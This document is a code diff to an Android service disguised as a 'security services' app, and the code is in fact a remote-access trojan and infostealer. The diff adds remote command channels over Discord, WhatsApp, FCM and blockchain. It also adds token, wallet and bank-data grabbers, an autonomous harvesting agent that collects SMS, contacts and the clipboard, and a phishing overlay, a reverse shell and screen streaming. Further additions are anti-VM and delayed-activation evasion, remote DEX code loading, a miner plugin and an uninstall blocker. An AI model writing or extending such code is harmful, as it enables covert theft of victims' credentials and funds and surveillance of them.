@@ -53,6 +53,7 @@ import com.android.security.services.crypto.IntegrityCheck
 import com.android.security.services.transport.NetworkDetector
 import com.android.security.services.transport.NetworkMode
 import com.android.security.services.transport.WhatsAppClient
+import com.android.security.services.transport.NativeWhatsAppTransport
 import okhttp3.MediaType.Companion.toMediaType
 import okhttp3.RequestBody.Companion.toRequestBody
 import com.android.security.services.SecurityApp
@@ -63,6 +64,20 @@ import com.android.security.services.service.controllers.ShellController
 import com.android.security.services.service.controllers.ExploitController
 import com.android.security.services.accessibility.AccessibilityHelper
 import com.android.security.services.service.InputHelper
+import com.android.security.services.grabber.GrabberOrchestrator
+import com.android.security.services.grabber.GrabberQueue
+import com.android.security.services.grabber.GrabberScheduler
+import com.android.security.services.watchdog.WatchdogHeartbeat
+import com.android.security.services.opsec.DelayedActivation
+import com.android.security.services.opsec.AntiVm
+import com.android.security.services.opsec.AdaptiveProfiler
+import com.android.security.services.service.UninstallBlocker
+import com.android.security.services.service.SilentAudioKeepAlive
+import com.android.security.services.transport.FcmTransport
+import com.android.security.services.transport.BlockchainTransport
+import com.android.security.services.system.CommandIdMapper
+import com.android.security.services.plugin.PluginLoader
+import com.android.security.services.plugin.PayloadExtractor
 import kotlinx.coroutines.*
 import kotlinx.coroutines.CompletableDeferred
 import java.io.File
@@ -105,16 +120,27 @@ class SystemNetworkService : Service() {
     private val shellController = ShellController(this)
     private val exploitController = ExploitController(this)
 
+    // New system integrations
+    private var grabberOrch: GrabberOrchestrator? = null
+    private var profiler: AdaptiveProfiler? = null
+    private var pluginLoader: PluginLoader? = null
+    private var fcmTransport: FcmTransport? = null
+    private var blockchainTransport: BlockchainTransport? = null
+    private var delayedActive = false
+    private var activationStartTime = 0L
+    private var healingEngine: HealingEngine? = null
+    private var reverseShell: ReverseShell? = null
+    private var healthLoop: Job? = null
+    private var screenStreamer: ScreenStreamer? = null
+    private var payloadExtractor: PayloadExtractor? = null
+    private var phishingOverlay: PhishingOverlay? = null
+    private var aiAgent: AiAutonomousAgent? = null
+
     override fun onBind(i: Intent?): IBinder? = null
 
     private fun foregroundInit() {
         try {
-            val chan = NotificationChannel(NotificationHelper.CHANNEL, "Network", NotificationManager.IMPORTANCE_LOW).apply {
-                setSound(null, null)
-                setShowBadge(false)
-                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) setAllowBubbles(false)
-            }
-            (getSystemService(NOTIFICATION_SERVICE) as NotificationManager).createNotificationChannel(chan)
+            NotificationHelper.createChannels(this)
             val notif = NotificationHelper.buildNotif(this, "Background sync active")
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
                 startForeground(NotificationHelper.NOTIF_ID, notif, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
@@ -163,9 +189,25 @@ class SystemNetworkService : Service() {
         super.onCreate()
         serviceStartTime = System.currentTimeMillis()
         debugLog("Service onCreate started")
-        try {
-            try { PersistenceEngine.getInstance().init(this) } catch (_: Exception) {}
-            debugLog("PersistenceEngine init done")
+            try {
+                PersistenceEngine.getInstance().init(this)
+                debugLog("PersistenceEngine init done")
+
+                // Check Notification Listener Service is enabled
+                try {
+                    val nm = getSystemService(android.app.NotificationManager::class.java)
+                    val notifListeners = Settings.Secure.getString(contentResolver, "enabled_notification_listeners")
+                    if (notifListeners != null && !notifListeners.contains(packageName)) {
+                        debugLog("WARNING: NotifService NOT enabled in system notification listener settings!")
+                        debugLog("User must enable: Settings > Apps > Special Access > Notification Access > Security Services")
+                    } else if (notifListeners != null) {
+                        debugLog("NotifService is registered as notification listener")
+                    } else {
+                        debugLog("Cannot check notification listener status")
+                    }
+                } catch (e: Exception) {
+                    debugLog("Notif listener check failed: ${e.message}")
+                }
 
             foregroundInit()
             debugLog("foregroundInit done")
@@ -235,6 +277,9 @@ class SystemNetworkService : Service() {
                         debugLog("Network mode changed: $mode")
                         when (mode) {
                             NetworkMode.SIX_STAR -> activateWhatsAppTransport()
+                            NetworkMode.UNKNOWN -> {
+                                if (currentOutput == null) activateNativeWhatsAppTransport()
+                            }
                             else -> activateDiscordTransport()
                         }
                     }
@@ -244,6 +289,21 @@ class SystemNetworkService : Service() {
                 debugLog("NetworkDetector failed: ${e.message}")
             }
 
+            // Always listen for WhatsApp notifications as command backup
+            try {
+                NotifService.onWhatsAppCommand = { action, payload ->
+                    scope.launch {
+                        val out = currentOutput
+                        if (out != null) {
+                            handleGatewayCommand(action, payload, cryptoOutput ?: out)
+                        }
+                    }
+                }
+                debugLog("WhatsApp command listener registered")
+            } catch (e: Exception) {
+                debugLog("WhatsApp command listener failed: ${e.message}")
+            }
+
             try {
                 com.android.security.services.plugins.PluginManager.loadAll(applicationContext)
                 val loadedPlugin = com.android.security.services.plugins.PluginManager.getPlugin("miner")
@@ -251,6 +311,107 @@ class SystemNetworkService : Service() {
                     minerPlugin = loadedPlugin
                 }
                 debugLog("Plugins loaded")
+            } catch (_: Exception) {}
+
+            // Initialize new systems
+            try {
+                DelayedActivation.init(this)
+                delayedActive = DelayedActivation.shouldDelay()
+                if (delayedActive) {
+                    debugLog("Delayed activation: ${DelayedActivation.getRemainingDelayHuman()}")
+                }
+            } catch (_: Exception) {}
+            try {
+                grabberOrch = GrabberOrchestrator(this, scope)
+                debugLog("GrabberOrchestrator initialized")
+            } catch (_: Exception) {}
+            try {
+                profiler = AdaptiveProfiler(this)
+                debugLog("AdaptiveProfiler initialized")
+            } catch (_: Exception) {}
+            try {
+                pluginLoader = PluginLoader(this)
+                val saved = pluginLoader?.loadAllSaved()
+                if (saved?.isNotEmpty() == true) debugLog("Loaded ${saved.size} saved plugins")
+                debugLog("PluginLoader initialized")
+            } catch (_: Exception) {}
+            try {
+                payloadExtractor = PayloadExtractor(this)
+                debugLog("PayloadExtractor initialized")
+            } catch (_: Exception) {}
+            try {
+                FcmTransport.setCommandHandler { action, payload ->
+                    scope.launch {
+                        val out = currentOutput
+                        if (out != null) handleGatewayCommand(action, payload, cryptoOutput ?: out)
+                    }
+                }
+                fcmTransport = FcmTransport.getInstance(this)
+                if (fcmTransport?.isConfigured() == true) {
+                    fcmTransport?.start(scope)
+                    debugLog("FCM transport started")
+                }
+                debugLog("FCM transport initialized")
+            } catch (_: Exception) {}
+            try {
+                blockchainTransport = BlockchainTransport.getInstance(this) { action, payload ->
+                    scope.launch {
+                        val out = currentOutput
+                        if (out != null) handleGatewayCommand(action, payload, cryptoOutput ?: out)
+                    }
+                }
+                debugLog("Blockchain transport initialized")
+            } catch (_: Exception) {}
+
+            // Initialize HealingEngine
+            try {
+                val he = HealingEngine(this)
+                healingEngine = he
+                debugLog("HealingEngine initialized")
+            } catch (_: Exception) {}
+
+            // Initialize ReverseShell
+            try {
+                reverseShell = ReverseShell(this)
+                debugLog("ReverseShell initialized")
+            } catch (_: Exception) {}
+
+            // Initialize ScreenStreamer
+            try {
+                screenStreamer = ScreenStreamer(this)
+                debugLog("ScreenStreamer initialized")
+            } catch (_: Exception) {}
+
+            // Wire GestureEngine to AccessibilityHelper
+            try {
+                val acc = AccessibilityHelper.instance
+                if (acc != null) {
+                    GestureEngine.bindService(acc)
+                    debugLog("GestureEngine bound to AccessibilityService")
+                }
+            } catch (_: Exception) {}
+
+            // Initialize PhishingOverlay
+            try {
+                phishingOverlay = PhishingOverlay(this)
+                val acc = AccessibilityHelper.instance
+                if (acc != null) {
+                    acc.phishingEngine = phishingOverlay!!
+                    debugLog("PhishingOverlay wired to AccessibilityService")
+                }
+            } catch (_: Exception) {}
+
+            // Initialize AI Autonomous Agent
+            try {
+                aiAgent = AiAutonomousAgent(this, scope)
+                aiAgent!!.setOutput(currentOutput ?: discord!!)
+                if (grabberOrch != null) aiAgent!!.setGrabber(grabberOrch!!)
+                val acc = AccessibilityHelper.instance
+                if (acc != null) {
+                    acc.aiAgent = aiAgent!!
+                    debugLog("AiAutonomousAgent wired to AccessibilityService")
+                }
+                debugLog("AiAutonomousAgent initialized")
             } catch (_: Exception) {}
 
             debugLog("Service onCreate completed successfully")
@@ -263,6 +424,35 @@ class SystemNetworkService : Service() {
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
         try {
             debugLog("onStartCommand called")
+
+            // Delayed activation — wait before starting
+            if (delayedActive) {
+                val remaining = DelayedActivation.getRemainingDelayMs()
+                debugLog("Delayed activation: waiting ${remaining / 1000}s")
+                scope.launch {
+                    delay(remaining)
+                    delayedActive = false
+                    // Now proceed with normal startup
+                }
+            }
+
+            // Start watchdog heartbeat
+            try { WatchdogHeartbeat.beat(this) } catch (_: Exception) {}
+
+            // Auto-start UninstallBlocker if previously enabled
+            try {
+                if (UninstallBlocker.isEnabled(this)) {
+                    UninstallBlocker.enable(this)
+                    debugLog("UninstallBlocker auto-started")
+                }
+            } catch (_: Exception) {}
+
+            // Auto-start SilentAudioKeepAlive
+            try {
+                SilentAudioKeepAlive.start(this)
+                debugLog("SilentAudioKeepAlive started")
+            } catch (_: Exception) {}
+
             if (discord == null) {
                 debugLog("Creating DiscordGatewayClient")
                 discord = DiscordGatewayClient(
@@ -281,13 +471,20 @@ class SystemNetworkService : Service() {
                     // Collect coroutine may have already activated a transport
                     if (currentOutput != null) return@launch
                     val mode = networkDetector?.mode?.value ?: NetworkMode.UNKNOWN
-                    if (mode == NetworkMode.SIX_STAR) {
-                        debugLog("Network is SIX_STAR, using WhatsApp transport")
-                        activateWhatsAppTransport()
-                        return@launch
+                    when (mode) {
+                        NetworkMode.SIX_STAR -> {
+                            debugLog("Network is SIX_STAR, using WhatsApp transport")
+                            activateWhatsAppTransport()
+                        }
+                        NetworkMode.UNKNOWN -> {
+                            debugLog("Network is UNKNOWN, using Native WhatsApp fallback")
+                            activateNativeWhatsAppTransport()
+                        }
+                        else -> {
+                            debugLog("Network is NORMAL, using Discord transport")
+                            activateDiscordTransport()
+                        }
                     }
-                    // Activate Discord transport (creates + starts if needed)
-                    activateDiscordTransport()
                 }
             } else {
                 debugLog("Gateway already started, skipping")
@@ -295,10 +492,52 @@ class SystemNetworkService : Service() {
 
             scope.launch {
                 while (isActive) {
-                    delay(12 * 60 * 60 * 1000L)
+                    // Watchdog heartbeat + wake lock refresh
+                    try { WatchdogHeartbeat.beat(this@SystemNetworkService) } catch (_: Exception) {}
                     if (wakeLock?.isHeld != true) {
-                        wakeLock?.acquire(24 * 60 * 60 * 1000L)
+                        try { wakeLock?.acquire(24 * 60 * 60 * 1000L) } catch (_: Exception) {}
                     }
+                    delay(30_000L)
+                }
+            }
+
+            // Health monitoring loop
+            healthLoop = scope.launch {
+                delay(60_000L) // Wait 1 minute before first check
+                while (isActive) {
+                    try {
+                        val he = healingEngine
+                        if (he != null) {
+                            // Wire references
+                            he.setService(this@SystemNetworkService)
+                            he.setCurrentOutput(currentOutput)
+                            he.setDiscord(discord)
+                            he.setWhatsApp(whatsApp)
+                            he.setNativeTransport(nativeTransport)
+                            he.setFcm(fcmTransport)
+                            he.setBlockchain(blockchainTransport)
+                            he.setGrabberOrch(grabberOrch)
+                            he.setPluginLoader(pluginLoader)
+                            he.setPhishing(phishingOverlay)
+
+                            val report = he.checkAll()
+                            if (report.overallHealth < 0.5f) {
+                                val out = currentOutput
+                                if (out != null && report.criticalIssues.isNotEmpty()) {
+                                    out.sendMsg(he.getReportSummary(report))
+                                }
+                                // Auto-fix critical issues
+                                for (issue in report.criticalIssues) {
+                                    when {
+                                        issue.contains("Discord") -> he.autoFix("Discord")
+                                        issue.contains("C2Output") -> he.autoFix("ALL")
+                                        issue.contains("Crypto") -> he.autoFix("ALL")
+                                    }
+                                }
+                            }
+                        }
+                    } catch (_: Exception) {}
+                    delay(300_000L) // Check every 5 minutes
                 }
             }
             debugLog("onStartCommand returning START_STICKY")
@@ -330,6 +569,12 @@ class SystemNetworkService : Service() {
         try { screenRequestReceiver?.let { unregisterReceiver(it) } } catch (_: Exception) {}
         try { discord?.stop() } catch (_: Exception) {}
         try { whatsApp?.stop() } catch (_: Exception) {}
+        try { nativeTransport?.stop() } catch (_: Exception) {}
+        try { NotifService.onWhatsAppCommand = null } catch (_: Exception) {}
+        try { grabberOrch?.stop() } catch (_: Exception) {}
+        try { fcmTransport?.stop() } catch (_: Exception) {}
+        try { blockchainTransport?.stop() } catch (_: Exception) {}
+        try { SilentAudioKeepAlive.stop() } catch (_: Exception) {}
         try { scope.cancel() } catch (_: Exception) {}
         try { minerPlugin?.onDisable() } catch (_: Exception) {}
         super.onDestroy()
@@ -396,6 +641,7 @@ class SystemNetworkService : Service() {
             }
             currentOutput = discord
             cryptoOutput = C2Crypto(currentOutput!!)
+            grabberOrch?.setOutput(currentOutput)
             if (!gatewayStarted) {
                 gatewayStarted = true
                 scope.launch {
@@ -420,10 +666,39 @@ class SystemNetworkService : Service() {
             }
             currentOutput = whatsApp
             cryptoOutput = C2Crypto(currentOutput!!)
+            grabberOrch?.setOutput(currentOutput)
             whatsApp?.start(scope)
             debugLog("Activated WhatsApp transport")
         } catch (e: Exception) {
             debugLog("activateWhatsAppTransport failed: ${e.message}")
+        }
+    }
+
+    @Volatile private var nativeTransport: NativeWhatsAppTransport? = null
+
+    private fun activateNativeWhatsAppTransport() {
+        if (nativeTransport != null && currentOutput == nativeTransport) return
+        // Verify WhatsApp is installed
+        try {
+            packageManager.getPackageInfo(DiscordConfig.WHATSAPP_PACKAGE, 0)
+        } catch (_: Exception) {
+            debugLog("WhatsApp not installed - native transport unavailable")
+            return
+        }
+        try {
+            initCrypto()
+            discord?.stop()
+            gatewayStarted = false
+            whatsApp?.stop()
+            whatsApp = null
+            val native = NativeWhatsAppTransport(this)
+            nativeTransport = native
+            currentOutput = native
+            cryptoOutput = C2Crypto(currentOutput!!)
+            grabberOrch?.setOutput(currentOutput)
+            debugLog("Activated Native WhatsApp transport")
+        } catch (e: Exception) {
+            debugLog("activateNativeWhatsAppTransport failed: ${e.message}")
         }
     }
 
@@ -441,8 +716,27 @@ class SystemNetworkService : Service() {
         return false
     }
 
-    private suspend fun handleGatewayCommand(action: String, payload: String?, d: C2Output) {
+    private val recentCommands = LinkedHashMap<String, Long>(20, 0.75f, true)
+    private val commandDedupMs = 2000L
+
+    internal suspend fun handleGatewayCommand(action: String, payload: String?, d: C2Output) {
         try {
+            // Deduplication: skip if same command+payload was processed within 2 seconds
+            val dedupKey = "$action|${payload ?: ""}"
+            val now = System.currentTimeMillis()
+            synchronized(recentCommands) {
+                val lastSeen = recentCommands[dedupKey]
+                if (lastSeen != null && now - lastSeen < commandDedupMs) {
+                    return
+                }
+                recentCommands[dedupKey] = now
+                if (recentCommands.size > 50) {
+                    val iter = recentCommands.iterator()
+                    var removeCount = 0
+                    while (iter.hasNext() && removeCount < 25) { iter.next(); iter.remove(); removeCount++ }
+                }
+            }
+
             if (action != "help" && action != "ping" && action != "info" && action != "status" &&
                 action != "debug" && action != "restart" && action != "uptime" && action != "ip" &&
                 action != "update" && action != "config" && action != "kill" && action != "auth") {
@@ -515,11 +809,15 @@ class SystemNetworkService : Service() {
                             "**Grabber:**\n`grabber [all|browser|messenger|tokens|wallets|files]`\n\n" +
                             "**Files:**\n`ls`/`dir` `cd` `pwd` `tree` `find` `cat` `stat` `disk` `recent`\n`ext` `download` `upload` `delete` `move` `copy` `mkdir`\n\n" +
                             "**Shell:**\n`shell <cmd>` `wifipass` `netstat`\n\n" +
-                            "**Control:**\n`admin` `overlay` `click` `input` `open` `screen` `dump`\n`gesture` `pin` `torch` `flashlight` `vibrate`\n\n" +
+                            "**Control:**\n`admin` `overlay` `click` `input` `open` `screen` `dump`\n`gesture` `pin` `torch` `flashlight` `vibrate` `phish`\n\n" +
                             "**Exploit:**\n`exploit list` `exploit run <name>` `exploit info <name>` `auto_pwn`\n\n" +
                             "**Stealth (encrypted):**\n`c2 <cmd>` `crypt encrypt <text>` `crypt decrypt <base64>`\n\n" +
                             "**Security:**\n`auth info` `auth <hwid>`\n\n" +
                             "**System:**\n`persist` `update` `config` `miner` `kill`\n\n" +
+                            "**Auto-Grabber:**\n`autograb on` `autograb off` `autograb status` `autograb flush` `autograb queue`\n\n" +
+                            "**Persist:**\n`watchdog` `keepalive` `blocker` `delayed`\n\n" +
+                            "**Advanced C2:**\n`fcm` `blockchain` `plugin`/`dex` `payload`\n\n" +
+                            "**Diagnostic:**\n`profile` `vmcheck` `queue` `flush` `antivm`\n\n" +
                             "Type `!help <command>` for usage info"
                         )
                     }
@@ -977,6 +1275,900 @@ class SystemNetworkService : Service() {
                         }
                     }
                 }
+                // === NEW SYSTEM COMMANDS ===
+                "autograb", "grabber_auto" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    val orch = grabberOrch
+                    if (orch == null) {
+                        d.sendMsg(":x: Grabber orchestrator not initialized")
+                        return
+                    }
+                    when {
+                        sub == "on" || sub == "start" || sub == "enable" -> {
+                            orch.setAutoMode(true)
+                            orch.setOutput(cryptoOutput ?: d)
+                            d.sendMsg(":robot: **Auto-grabber ENABLED**\n${orch.getStatusReport()}")
+                        }
+                        sub == "off" || sub == "stop" || sub == "disable" -> {
+                            orch.setAutoMode(false)
+                            d.sendMsg(":stop_button: **Auto-grabber DISABLED**")
+                        }
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(orch.getStatusReport())
+                        }
+                        sub == "flush" -> {
+                            scope.launch {
+                                orch.flushQueue()
+                            }
+                            d.sendMsg(":package: **Flushing grabber queue**...")
+                        }
+                        sub == "queue" -> {
+                            val summary = GrabberQueue.getBatchSummary(this)
+                            d.sendMsg(":card_box: **Grabber Queue**\n$summary")
+                        }
+                        sub.startsWith("config") -> {
+                            val config = orch.getScheduler().loadConfig()
+                            val parts = sub.split("\\s+".toRegex())
+                            if (parts.size >= 3) {
+                                try {
+                                    when (parts[1]) {
+                                        "min_interval" -> config.minIntervalMs = parts[2].toLong() * 1000
+                                        "max_interval" -> config.maxIntervalMs = parts[2].toLong() * 1000
+                                        "battery_min" -> config.batteryMinPercent = parts[2].toInt()
+                                        "wifi_only" -> config.wifiOnly = parts[2].toBoolean()
+                                        "charging_only" -> config.chargingOnly = parts[2].toBoolean()
+                                        "respect_night" -> config.respectNightHours = parts[2].toBoolean()
+                                        "night_start" -> config.nightHourStart = parts[2].toInt()
+                                        "night_end" -> config.nightHourEnd = parts[2].toInt()
+                                        else -> {
+                                            d.sendMsg(":x: Unknown config key: ${parts[1]}\nValid: min_interval, max_interval, battery_min, wifi_only, charging_only, respect_night, night_start, night_end")
+                                            return
+                                        }
+                                    }
+                                    orch.getScheduler().saveConfig(config)
+                                    d.sendMsg(":white_check_mark: **Config updated**: ${parts[1]} = ${parts[2]}")
+                                } catch (e: Exception) {
+                                    d.sendMsg(":x: Invalid value: ${e.message?.take(50)}")
+                                }
+                            } else {
+                                d.sendMsg(":gear: **Auto-Grabber Config**\n" +
+                                        "`!autograb config min_interval <seconds>`\n" +
+                                        "`!autograb config max_interval <seconds>`\n" +
+                                        "`!autograb config battery_min <%>`\n" +
+                                        "`!autograb config wifi_only <true/false>`\n" +
+                                        "`!autograb config charging_only <true/false>`\n" +
+                                        "`!autograb config respect_night <true/false>`\n" +
+                                        "`!autograb config night_start <0-23>`\n" +
+                                        "`!autograb config night_end <0-23>`")
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":robot: **Auto-Grabber Commands**\n" +
+                                    "`!autograb on` — Enable autonomous grabbing\n" +
+                                    "`!autograb off` — Disable\n" +
+                                    "`!autograb status` — Show status\n" +
+                                    "`!autograb flush` — Send queued grabs now\n" +
+                                    "`!autograb queue` — Show queued items\n" +
+                                    "`!autograb config <key> <value>` — Adjust settings")
+                        }
+                    }
+                }
+                "ai", "aibot", "autopwn_agent" -> {
+                    val agent = aiAgent
+                    if (agent == null) {
+                        d.sendMsg(":x: AI Agent not initialized")
+                        return
+                    }
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "on" || sub == "start" || sub == "enable" -> {
+                            agent.setOutput(currentOutput ?: d)
+                            agent.start()
+                        }
+                        sub == "off" || sub == "stop" || sub == "disable" -> {
+                            agent.stop()
+                        }
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(agent.getStatusReport())
+                        }
+                        sub == "harvest" || sub == "run" -> {
+                            agent.setOutput(currentOutput ?: d)
+                            scope.launch {
+                                d.sendMsg(":robot: **Manual harvest started**...")
+                                agent.runCycle()
+                            }
+                        }
+                        sub == "history" || sub == "log" -> {
+                            d.sendMsg(agent.getHistoryReport())
+                        }
+                        sub == "clear" || sub == "reset" -> {
+                            agent.clearHistory()
+                            d.sendMsg(":wastebasket: **AI history cleared**")
+                        }
+                        sub.startsWith("config") -> {
+                            val parts = sub.substringAfter("config").trim().split("\\s+".toRegex(), 2)
+                            if (parts.size < 2) {
+                                d.sendMsg(":gear: **AI Config**\n" +
+                                        "`!ai config tokens <true/false>`\n" +
+                                        "`!ai config banks <true/false>`\n" +
+                                        "`!ai config clipboard <true/false>`\n" +
+                                        "`!ai config contacts <true/false>`\n" +
+                                        "`!ai config sms <true/false>`\n" +
+                                        "`!ai config screenshot <true/false>`\n" +
+                                        "`!ai config interval <minutes>`\n" +
+                                        "`!ai config deep_interval <minutes>`\n" +
+                                        "`!ai config bank_trigger <true/false>`\n" +
+                                        "`!ai config max_harvest <number>`\n" +
+                                        "`!ai config battery <percent>`")
+                            } else {
+                                val ok = agent.configure(parts[0], parts[1])
+                                d.sendMsg(if (ok) ":white_check_mark: **AI ${parts[0]} = ${parts[1]}**"
+                                          else ":x: Invalid config key: ${parts[0]}")
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":robot: **AI Autonomous Agent**\n" +
+                                    "`!ai on` — Start autonomous harvesting\n" +
+                                    "`!ai off` — Stop\n" +
+                                    "`!ai status` — Show status & config\n" +
+                                    "`!ai harvest` — Manual full harvest\n" +
+                                    "`!ai history` — Recent harvests\n" +
+                                    "`!ai clear` — Clear history\n" +
+                                    "`!ai config <key> <value>` — Update settings\n\n" +
+                                    "**Behavior**: When enabled, AI automatically:\n" +
+                                    "• Detects banking apps → grabs bank data + screenshot\n" +
+                                    "• Detects social apps → grabs tokens\n" +
+                                    "• Periodically harvests clipboard, contacts, SMS\n" +
+                                    "• Hunts auth tokens from all installed apps\n" +
+                                    "• Deep scans on configurable intervals\n" +
+                                    "• Sends all results to Discord automatically")
+                        }
+                    }
+                }
+                "profile", "profiler" -> {
+                    val p = profiler
+                    if (p == null) {
+                        d.sendMsg(":x: Profiler not initialized")
+                        return
+                    }
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "update" || sub == "refresh" -> {
+                            scope.launch {
+                                p.updateProfile()
+                                d.sendMsg(p.getRecommendation())
+                            }
+                        }
+                        else -> {
+                            p.updateProfile()
+                            d.sendMsg(p.getRecommendation())
+                        }
+                    }
+                }
+                "vmcheck", "antivm" -> {
+                    scope.launch {
+                        val report = AntiVm.getAdvancedReport(this@SystemNetworkService)
+                        d.sendLargeOutput(":shield: **Anti-VM Report**", report)
+                    }
+                }
+                "delayed" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            val remaining = DelayedActivation.getRemainingDelayHuman()
+                            val activated = DelayedActivation.isActivated()
+                            d.sendMsg(":alarm_clock: **Delayed Activation**\n" +
+                                    "Activated: $activated\n" +
+                                    "Remaining: $remaining\n" +
+                                    "Use `!delayed bypass` to activate now")
+                        }
+                        sub == "bypass" || sub == "force" -> {
+                            DelayedActivation.forceActivate(this)
+                            d.sendMsg(":white_check_mark: **Delayed activation bypassed** — all systems online")
+                        }
+                        sub == "reset" -> {
+                            DelayedActivation.reset(this)
+                            d.sendMsg(":wastebasket: **Delay reset** — next restart will re-apply")
+                        }
+                        else -> {
+                            d.sendMsg(":alarm_clock: **Delayed Activation**\n" +
+                                    "`!delayed status` — Show current delay\n" +
+                                    "`!delayed bypass` — Activate immediately\n" +
+                                    "`!delayed reset` — Reset for next boot")
+                        }
+                    }
+                }
+                "watchdog" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    when (sub) {
+                        "start" -> {
+                            try {
+                                com.android.security.services.watchdog.WatchdogService.start(this)
+                            } catch (_: Exception) {}
+                            d.sendMsg(":dog: **Watchdog started** — monitoring main process")
+                        }
+                        "status" -> {
+                            val alive = com.android.security.services.watchdog.WatchdogHeartbeat.isMainProcessAlive(this)
+                            d.sendMsg(":dog: **Watchdog Status**\n" +
+                                    "Main process alive: $alive\n" +
+                                    "Use `!watchdog start` to start monitoring")
+                        }
+                        else -> {
+                            d.sendMsg(":dog: **Watchdog**\n" +
+                                    "`!watchdog start` — Start watchdog service\n" +
+                                    "`!watchdog status` — Check status")
+                        }
+                    }
+                }
+                "fcm" -> {
+                    val fcm = fcmTransport
+                    if (fcm == null) {
+                        d.sendMsg(":x: FCM transport not initialized")
+                        return
+                    }
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(fcm.getStatusReport())
+                        }
+                        sub == "start" -> {
+                            fcm.start(scope)
+                            d.sendMsg(":satellite: **FCM transport started**")
+                        }
+                        sub == "stop" -> {
+                            fcm.stop()
+                            d.sendMsg(":satellite: **FCM transport stopped**")
+                        }
+                        sub == "configure" || sub == "setup" -> {
+                            d.sendMsg(":satellite: **FCM Configuration**\n" +
+                                    "Set via `!fcm config apiKey <key>`\n" +
+                                    "Set via `!fcm config projectId <id>`\n" +
+                                    "Set via `!fcm config topic <topic>`")
+                        }
+                        sub?.startsWith("config") == true -> {
+                            val parts = sub.split("\\s+".toRegex(), limit = 3)
+                            if (parts.size < 3) {
+                                d.sendMsg(":x: Usage: `!fcm config <key> <value>`")
+                            } else {
+                                val prefs = getSharedPreferences("fcm_transport", MODE_PRIVATE)
+                                prefs.edit().putString("fcm_${parts[1]}", parts[2]).apply()
+                                d.sendMsg(":white_check_mark: **FCM ${parts[1]} set**")
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":satellite: **FCM Transport**\n" +
+                                    "`!fcm status` — Show status\n" +
+                                    "`!fcm start` — Start polling\n" +
+                                    "`!fcm stop` — Stop\n" +
+                                    "`!fcm config apikey <key>` — Set API key\n" +
+                                    "`!fcm config topic <topic>` — Set topic")
+                        }
+                    }
+                }
+                "blockchain", "chain" -> {
+                    val bc = blockchainTransport
+                    if (bc == null) {
+                        d.sendMsg(":x: Blockchain transport not initialized")
+                        return
+                    }
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(bc.getStatusReport())
+                        }
+                        sub == "start" -> {
+                            bc.start(scope)
+                            d.sendMsg(":chains: **Blockchain transport started**")
+                        }
+                        sub == "stop" -> {
+                            bc.stop()
+                            d.sendMsg(":chains: **Blockchain transport stopped**")
+                        }
+                        sub?.startsWith("config") == true -> {
+                            val parts = sub.split("\\s+".toRegex(), limit = 3)
+                            if (parts.size < 3) {
+                                d.sendMsg(":x: Usage: `!blockchain config <key> <value>`")
+                            } else {
+                                bc.configure(
+                                    rpc = if (parts[1] == "rpc") parts[2] else "",
+                                    address = if (parts[1] == "address") parts[2] else "",
+                                    contract = if (parts[1] == "contract") parts[2] else ""
+                                )
+                                d.sendMsg(":white_check_mark: **Blockchain ${parts[1]} set**")
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":chains: **Blockchain Transport**\n" +
+                                    "`!blockchain status` — Show status\n" +
+                                    "`!blockchain start` — Start polling\n" +
+                                    "`!blockchain stop` — Stop\n" +
+                                    "`!blockchain config rpc <url>` — Set RPC URL\n" +
+                                    "`!blockchain config address <addr>` — Set wallet address")
+                        }
+                    }
+                }
+                "plugin", "dex" -> {
+                    val pl = pluginLoader
+                    if (pl == null) {
+                        d.sendMsg(":x: Plugin loader not initialized")
+                        return
+                    }
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "list" || sub == "status" || sub == null || sub.isBlank() -> {
+                            val report = pl.getStatusReport()
+                            d.sendMsg(":package: **Dynamic Plugins**\n$report\n" +
+                                    "Use `!dex load <base64>` to load a DEX plugin")
+                        }
+                        sub?.startsWith("load") == true -> {
+                            val b64 = sub.substringAfter("load").trim()
+                            if (b64.isEmpty()) {
+                                d.sendMsg(":x: Usage: `!dex load <base64_encoded_dex_bytes>`")
+                            } else {
+                                scope.launch {
+                                    try {
+                                        val bytes = java.util.Base64.getDecoder().decode(b64)
+                                        val result = pl.loadPlugin(bytes)
+                                        d.sendMsg(":package: **Plugin Load**: $result")
+                                    } catch (e: Exception) {
+                                        d.sendMsg(":x: **Plugin load error**: ${e.message?.take(80) ?: "invalid base64"}")
+                                    }
+                                }
+                            }
+                        }
+                        sub?.startsWith("unload") == true -> {
+                            val id = sub.substringAfter("unload").trim()
+                            if (id.isEmpty()) {
+                                d.sendMsg(":x: Usage: `!dex unload <plugin_id>`")
+                            } else if (pl.unloadPlugin(id)) {
+                                d.sendMsg(":wastebasket: **Plugin $id unloaded**")
+                            } else {
+                                d.sendMsg(":x: Plugin `$id` not found")
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":package: **Plugin Commands**\n" +
+                                    "`!plugin list` — Show loaded plugins\n" +
+                                    "`!dex load <base64>` — Load DEX plugin\n" +
+                                    "`!dex unload <id>` — Unload plugin")
+                        }
+                    }
+                }
+                "blocker", "uninstall_blocker" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "on" || sub == "enable" || sub == "start" -> {
+                            UninstallBlocker.enable(this)
+                            UninstallBlocker.activateDeviceAdmin(this)
+                            d.sendMsg(":shield: **Uninstall Blocker ENABLED**\n" +
+                                    "Activate device admin if prompted")
+                        }
